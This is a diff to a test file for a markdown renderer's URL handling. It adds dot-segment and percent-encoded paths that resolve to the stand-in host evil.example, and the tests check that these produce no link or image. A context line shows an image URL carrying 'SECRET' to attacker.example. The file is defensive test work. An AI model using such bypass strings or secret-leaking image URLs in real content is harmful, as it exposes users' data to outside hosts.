@@ -60,6 +60,12 @@ test.each<[string, string, UrlTransform, string]>([
     '<p><img src="https://proxy.example/?url=https%3A%2F%2Fattacker.example%2Fp.png%3Fd%3DSECRET" alt="p" /></p>\n',
   ],
   [
+    'a path on the site keeps `..` in its query',
+    '![c](c.png)',
+    () => '/files/raw?path=../c.png',
+    '<p><img src="/files/raw?path=../c.png" alt="c" /></p>\n',
+  ],
+  [
     'narrows: a link shows its label, a picture its description',
     '[a](https://example.com) ![b](https://example.com/b.png)',
     none,
@@ -112,6 +118,12 @@ test.each([
   '/\t/evil.example/p.png',
   '/\\evil.example/p.png',
   '\\\\evil.example/p.png',
+  '/..//evil.example/p.png',
+  '/.//evil.example/p.png',
+  '/a/..//evil.example/p.png',
+  '/a/..\\/evil.example/p.png',
+  '/%2e%2e//evil.example/p.png',
+  '/%2E.//evil.example/p.png',
   'evil.example/p.png',
   '',
 ])('a transform that gives %j makes no link and loads no picture', (result) => {
